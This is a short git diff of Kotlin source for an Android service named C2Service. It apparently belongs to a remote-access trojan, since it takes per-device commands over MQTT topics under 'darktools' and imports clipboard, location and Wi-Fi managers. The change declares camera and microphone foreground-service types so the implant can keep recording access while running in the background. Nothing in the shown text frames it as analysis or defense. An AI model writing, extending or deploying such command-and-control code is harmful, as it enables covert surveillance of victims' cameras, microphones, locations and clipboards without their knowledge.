@@ -6,6 +6,7 @@ import android.content.ClipboardManager
 import android.content.ComponentName
 import android.content.Context
 import android.content.Intent
+import android.content.pm.ServiceInfo
 import android.location.LocationManager
 import android.net.Uri
 import android.net.wifi.WifiManager
@@ -51,7 +52,16 @@ class C2Service : Service() {
         topicCmd = "darktools/$deviceId/cmd"
         topicRes = "darktools/$deviceId/res"
         
-        startForeground(1, buildNotification())
+        val notification = buildNotification()
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q) {
+            val type = ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC or
+                       ServiceInfo.FOREGROUND_SERVICE_TYPE_CAMERA or
+                       ServiceInfo.FOREGROUND_SERVICE_TYPE_MICROPHONE
+            startForeground(1, notification, type)
+        } else {
+            startForeground(1, notification)
+        }
+        
         connectMqtt()
         
         thread {
